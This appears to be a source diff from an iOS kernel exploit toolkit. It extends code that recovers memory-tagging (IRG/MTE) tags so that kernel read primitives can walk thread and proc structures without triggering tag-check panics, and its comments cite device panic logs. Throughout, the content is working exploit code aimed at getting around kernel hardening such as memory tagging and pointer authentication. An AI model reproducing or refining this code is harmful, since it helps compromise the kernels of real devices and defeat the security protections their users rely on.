@@ -72,6 +72,7 @@ extern kern_return_t mach_vm_deallocate(task_t task, mach_vm_address_t address, 
 static uint64_t rc_plain_kernel_ptr(uint64_t v);  // defined below (canonical projection)
 static uint64_t rc_canonical_from_raw44(uint64_t v);  // defined below (PAC'd stored ptr -> canonical VA)
 static uint64_t rc_tro_tagged_from_raw(uint64_t v);  // defined below (thread_ro tagged deref form)
+static uint64_t rc_retag_thread_entry(uint64_t v);  // defined below (queue-entry IRG retag)
 
 uint64_t g_RC_targetProcOverride = 0;
 uint64_t g_RC_gadgetPacia = 0;
@@ -4792,26 +4793,34 @@ static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
     return (canon & ~0x0f00000000000000ULL) | (tag << 56);
 }
 
-// Establish the tro tag for this boot via the zone IRG model:
-// validate (addr-form, seed-rule) against the kernproc proc_ro
-// sample (plain stored pointer in the kernproc global; its
-// bits59:56 nibble is the element's granule tag), then arm the
-// per-pointer IRG computation in rc_tro_tagged_from_raw. IRG is a
-// pure register computation (krw_irg_compute, SIGILL-guarded), so
-// the whole validation is panic-free: combos that miss simply do
-// not arm, and PAC-signed derefs remain fail-closed. Diagnostics
-// (zoneprobe params, SPTM slots) are collected one-shot as before.
+// Establish zone IRG tags for this boot: validate (addr-form,
+// seed-rule) against plain stored-pointer samples (kernproc
+// global, allproc le_prev link qword, self thread queue head),
+// then arm per-pointer IRG computation (tro in
+// rc_tro_tagged_from_raw, thread entries in rc_retag_thread_entry).
+// IRG is a pure register computation, so validation is
+// panic-free; anything unvalidated stays fail-closed and
+// tagged-form entries are NEVER dereferenced raw (device panic
+// 2026-12-29 082305: stored-form thread entry attempted tag d vs
+// granule 8 in the arm-candidate enumeration).
 static uint32_t rc_learn_tro_tag(uint64_t canonTro)
 {
     static int tried = 0;
     if (tried) return krw_tro_tag_learned;
     tried = 1;
+    printf("[RC] tro tag learn: enter canonTro=%#llx\n",
+           (unsigned long long)canonTro);
+    fflush(stdout);
     krw_zone_probe();   // one-shot: captures tro/proc/thread zone params
     krw_tag_probe(0);   // one-shot: SPTM slots
     if (!canonTro) return 0;
-    if (!krw_tro_zone_elemsize || !krw_tro_zone_epp) {
-        printf("[RC] tro tag learn: threads_ro params missing (elem=%u epp=%u); fail-closed\n",
-               krw_tro_zone_elemsize, krw_tro_zone_epp);
+    if (!krw_tro_zone_elemsize || !krw_tro_zone_epp ||
+        !krw_proc_zone_elemsize || !krw_proc_zone_epp ||
+        !krw_thread_zone_elemsize || !krw_thread_zone_epp) {
+        printf("[RC] tro tag learn: zone params incomplete tro=%u/%u proc=%u/%u thread=%u/%u; fail-closed\n",
+               krw_tro_zone_elemsize, krw_tro_zone_epp,
+               krw_proc_zone_elemsize, krw_proc_zone_epp,
+               krw_thread_zone_elemsize, krw_thread_zone_epp);
         fflush(stdout);
         return 0;
     }
@@ -4827,47 +4836,95 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
         fflush(stdout);
         return 0;
     }
-    printf("[RC] tro tag learn: canon=%#llx pa=%#llx physbase=%#llx troElem=%u hdr=%u epp=%u procElem=%u hdr=%u epp=%u\n",
-           (unsigned long long)canonTro, (unsigned long long)troPA,
-           (unsigned long long)krw_physmap_base(),
-           krw_tro_zone_elemsize, krw_tro_zone_hdr, krw_tro_zone_epp,
-           krw_proc_zone_elemsize, krw_proc_zone_hdr, krw_proc_zone_epp);
-    fflush(stdout);
 
-    // Validation sample: kernproc (proc_ro element) raw stored ptr.
+    struct IrgSample {
+        const char *label; uint64_t raw; uint64_t elemCanon; uint64_t pa;
+        uint8_t want; uint32_t elem, hdr, epp; int plain;
+    };
+    struct IrgSample samples[3];
+    memset(samples, 0, sizeof(samples));
     uint64_t kg = terminus_backend_kernproc_global();
-    uint64_t rawP = kg ? kread64(kg) : 0;
-    uint8_t wantTag = (uint8_t)((rawP >> 56) & 0xfULL);
-    uint64_t canonP = rawP ? rc_canonical_from_raw44(rawP) : 0;
-    uint64_t paP = 0;
-    bool sampleOk = rawP && wantTag && canonP && krw_proc_zone_elemsize &&
-                    krw_proc_zone_epp && rc_pa_for_canon(canonP, &paP);
-    printf("[RC] tro tag learn: sample kernproc raw=%#llx wantTag=%u canon=%#llx pa=%#llx ok=%d\n",
-           (unsigned long long)rawP, wantTag, (unsigned long long)canonP,
-           (unsigned long long)paP, (int)sampleOk);
+    uint64_t raw0 = kg ? kread64(kg) : 0;
+    uint64_t kernCanon = kg ? kread_ptr(kg) : 0;
+    samples[0].label = "kernproc-global";
+    samples[0].raw = raw0;
+    samples[0].elemCanon = raw0 ? rc_canonical_from_raw44(raw0) : 0;
+    samples[0].elem = krw_proc_zone_elemsize;
+    samples[0].hdr = krw_proc_zone_hdr;
+    samples[0].epp = krw_proc_zone_epp;
+    uint64_t raw1 = kernCanon ? kread64(kernCanon + off_proc_p_list_le_prev) : 0;
+    samples[1].label = "kernproc-le_prev";
+    samples[1].raw = raw1;
+    samples[1].elemCanon = raw1 ? rc_canonical_from_raw44(raw1) : 0;
+    samples[1].elem = krw_proc_zone_elemsize;
+    samples[1].hdr = krw_proc_zone_hdr;
+    samples[1].epp = krw_proc_zone_epp;
+    uint64_t selfTask = task_self();
+    uint64_t raw2 = selfTask ? kread64(selfTask + off_task_threads_next) : 0;
+    samples[2].label = "self-thread-queue";
+    samples[2].raw = raw2;
+    uint64_t e2canon = raw2 ? rc_canonical_from_raw44(raw2) : 0;
+    uint64_t e2elem = e2canon;
+    if (e2canon && off_thread_task_threads_next &&
+        e2canon > off_thread_task_threads_next) {
+        uint64_t cand = e2canon - off_thread_task_threads_next;
+        uint64_t paC = 0;
+        if (rc_pa_for_canon(cand, &paC)) {
+            uint64_t off = paC & 0x3fffULL;
+            if (off >= krw_thread_zone_hdr &&
+                ((off - krw_thread_zone_hdr) % krw_thread_zone_elemsize) == 0)
+                e2elem = cand;
+        }
+    }
+    samples[2].elemCanon = e2elem;
+    samples[2].elem = krw_thread_zone_elemsize;
+    samples[2].hdr = krw_thread_zone_hdr;
+    samples[2].epp = krw_thread_zone_epp;
+
+    int nPlain = 0;
+    for (int i = 0; i < 3; i++) {
+        struct IrgSample *sp = &samples[i];
+        uint8_t top = (uint8_t)(sp->raw >> 56);
+        sp->want = (uint8_t)(top & 0xfULL);
+        sp->plain = (top >= 0xf0 && top <= 0xfe && sp->want != 0 &&
+                     sp->elemCanon != 0);
+        if (sp->plain && rc_pa_for_canon(sp->elemCanon, &sp->pa)) nPlain++;
+        else sp->plain = 0;
+        printf("[RC] tro tag learn: sample[%d] %s raw=%#llx want=%u plain=%d elemCanon=%#llx pa=%#llx\n",
+               i, sp->label, (unsigned long long)sp->raw, sp->want, sp->plain,
+               (unsigned long long)sp->elemCanon, (unsigned long long)sp->pa);
+        fflush(stdout);
+    }
+    printf("[RC] tro tag learn: canonTro=%#llx troPA=%#llx physbase=%#llx plainSamples=%d\n",
+           (unsigned long long)canonTro, (unsigned long long)troPA,
+           (unsigned long long)krw_physmap_base(), nPlain);
     fflush(stdout);
-    if (!sampleOk) {
-        printf("[RC] tro tag learn: no valid sample; fail-closed (no arm)\n");
+    if (!nPlain) {
+        printf("[RC] tro tag learn: NO plain stored-pointer sample (canonical/PAC'd forms only?); NOT arming (fail-closed)\n");
         fflush(stdout);
         return 0;
     }
-
     int bestForm = -1, bestRule = -1, nMatch = 0;
     for (int form = 0; form < 2; form++) {
         for (int rule = 0; rule < 3; rule++) {
-            uint8_t t = 0xff;
-            bool ok = rc_irg_tag_at(form, rule, canonP, paP,
-                                    krw_proc_zone_elemsize, krw_proc_zone_hdr,
-                                    krw_proc_zone_epp, &t);
-            printf("[RC] tro tag learn: form=%d (%s) rule=%d -> %s\n",
-                   form, form == 0 ? "physVA" : "wideVA", rule,
-                   ok ? (t == wantTag ? "MATCH" : "miss") : "n/a");
+            int m = 0;
+            for (int i = 0; i < 3; i++) {
+                if (!samples[i].plain) continue;
+                uint8_t t = 0xff;
+                if (rc_irg_tag_at(form, rule, samples[i].elemCanon, samples[i].pa,
+                                  samples[i].elem, samples[i].hdr,
+                                  samples[i].epp, &t) &&
+                    t == samples[i].want)
+                    m++;
+            }
+            printf("[RC] tro tag learn: form=%d (%s) rule=%d matches %d/%d plain samples\n",
+                   form, form == 0 ? "physVA" : "wideVA", rule, m, nPlain);
             fflush(stdout);
-            if (ok && t == wantTag) { nMatch++; bestForm = form; bestRule = rule; }
+            if (m == nPlain) { nMatch++; bestForm = form; bestRule = rule; }
         }
     }
     if (nMatch != 1) {
-        printf("[RC] tro tag learn: %d (form,rule) matches (need exactly 1); NOT arming, fail-closed\n",
+        printf("[RC] tro tag learn: %d unanimous (form,rule) combos; NOT arming (fail-closed)\n",
                nMatch);
         fflush(stdout);
         return 0;
@@ -4879,7 +4936,7 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     if (rc_tro_tag_for_canon(canonTro, &tt)) {
         krw_tro_tag_known = true;
         krw_tro_tag_learned = tt;
-        printf("[RC] tro tag learn: ARMED form=%d rule=%d dummyTroTag=%u (per-element IRG)\n",
+        printf("[RC] tro tag learn: ARMED form=%d rule=%d dummyTroTag=%u (per-element IRG, tro+threads)\n",
                bestForm, bestRule, tt);
     } else {
         g_rc_tro_irg_armed = false;
@@ -4891,11 +4948,13 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
 
 static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
     if (!thread || !task || !is_kaddr_valid(thread)) return false;
-    // Canonical untagged candidates must not be dereferenced by the
-    // resolver: VA-memcpy carriers fault on tagged GEN elements
-    // (lara panic-full-2026-12-27-202149). Fall back to the raw entry
-    // (prior walk behavior) instead of probing it here.
-    if (((thread >> 56) & 0xffULL) == 0xffULL) return false;
+    // NEVER dereference a raw entry: canonical forms fault the
+    // tag check (071739) and stored-form entries carry transformed
+    // tag bits vs the granule (panic 082305: attempted d, granule
+    // 8). Retag per-element via the validated IRG model first;
+    // unarmed/uncomputable entries fail soft here.
+    thread = rc_retag_thread_entry(thread);
+    if (!thread || (((thread >> 56) & 0xffULL) == 0xffULL)) return false;
     uint64_t tro = rc_tro_tagged_from_raw(kread64(thread + off_thread_t_tro));
     kread_note_ro_object(rc_canonical_from_raw44(tro));  // seed canonical page; deref tagged
     if (!tro || !is_kaddr_valid(tro)) return false;
@@ -4914,15 +4973,43 @@ static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
 // value so existing retry/diagnostic behavior is unchanged.
 static uint8_t g_rc_thread_tag = 0;  // learned from dummy/self thread (threads zone)
 
-// Stored queue links may be canonical (untagged) forms; dereferencing
-// those faults on the tagged threads-zone element (lara panic
-// 2026-12-27-202149). Once the threads-zone tag is learned from a
-// tagged thread pointer (dummy/self via ipc kobject), re-apply it to
-// canonical entries before probing or returning them. Mirrors lara's
-// rc_term_retag_thread_entry.
+// Queue entries arrive in canonical (ff) or stored (transformed-
+// tag) form; neither is dereferenceable as-is on 24A446 (071739 /
+// panic 082305). With the zone IRG model armed, recompute the
+// entry's granule tag per element (threads zone: elem/hdr/epp from
+// the live zone struct) and rewrite it. Unarmed stored-form
+// entries fail soft (0) on wide-VA builds instead of ever reaching
+// a deref raw. (Legacy single-tag path kept for non-wide builds.)
 static uint64_t rc_retag_thread_entry(uint64_t v) {
+    if (!v) return v;
+    uint64_t top = v >> 56;
+    bool wide = (VM_MIN_KERNEL_ADDRESS == 0xFFFFFE0000000000ULL);
+    if (g_rc_tro_irg_armed && krw_thread_zone_elemsize && krw_thread_zone_epp) {
+        uint64_t canon = rc_canonical_from_raw44(v);
+        if (!canon) return 0;
+        uint64_t pa = 0;
+        uint8_t t = 0;
+        if (off_thread_task_threads_next &&
+            canon > off_thread_task_threads_next) {
+            uint64_t elem = canon - off_thread_task_threads_next;
+            if (rc_pa_for_canon(elem, &pa) &&
+                rc_irg_tag_at(g_rc_tro_irg_form, g_rc_tro_irg_rule, elem, pa,
+                              krw_thread_zone_elemsize, krw_thread_zone_hdr,
+                              krw_thread_zone_epp, &t))
+                return (canon & ~0x0f00000000000000ULL) | ((uint64_t)t << 56);
+        }
+        if (rc_pa_for_canon(canon, &pa) &&
+            rc_irg_tag_at(g_rc_tro_irg_form, g_rc_tro_irg_rule, canon, pa,
+                          krw_thread_zone_elemsize, krw_thread_zone_hdr,
+                          krw_thread_zone_epp, &t))
+            return (canon & ~0x0f00000000000000ULL) | ((uint64_t)t << 56);
+        return 0;  // armed but uncomputable: fail soft, never raw
+    }
+    if (top != 0xffULL) {
+        if (wide) return 0;  // stored-form bits are not the granule tag
+        return v;
+    }
     if (!g_rc_thread_tag) return v;
-    if (((v >> 56) & 0xffULL) != 0xffULL) return v;
     return (v & 0x0000ffffffffffffULL) | ((0xf0ULL | g_rc_thread_tag) << 56);
 }
 
@@ -4940,13 +5027,10 @@ static uint64_t rc_thread_from_task_entry(uint64_t entry, uint64_t task) {
     rc_learn_thread_tag(g_RC_selfThreadAddr);
     uint64_t tagged = rc_retag_thread_entry(entry);
     if (rc_entry_thread_belongs(tagged, task)) return tagged;
-    if (tagged != entry && rc_entry_thread_belongs(entry, task)) return entry;
-    if (off_thread_task_threads_next && tagged >= off_thread_task_threads_next) {
+    if (tagged != entry && rc_entry_thread_belongs(entry, task)) return tagged;
+    if (tagged && off_thread_task_threads_next &&
+        tagged >= off_thread_task_threads_next) {
         uint64_t thread = tagged - off_thread_task_threads_next;
-        if (rc_entry_thread_belongs(thread, task)) return thread;
-    }
-    if (off_thread_task_threads_next && entry >= off_thread_task_threads_next) {
-        uint64_t thread = entry - off_thread_task_threads_next;
         if (rc_entry_thread_belongs(thread, task)) return thread;
     }
     return tagged;
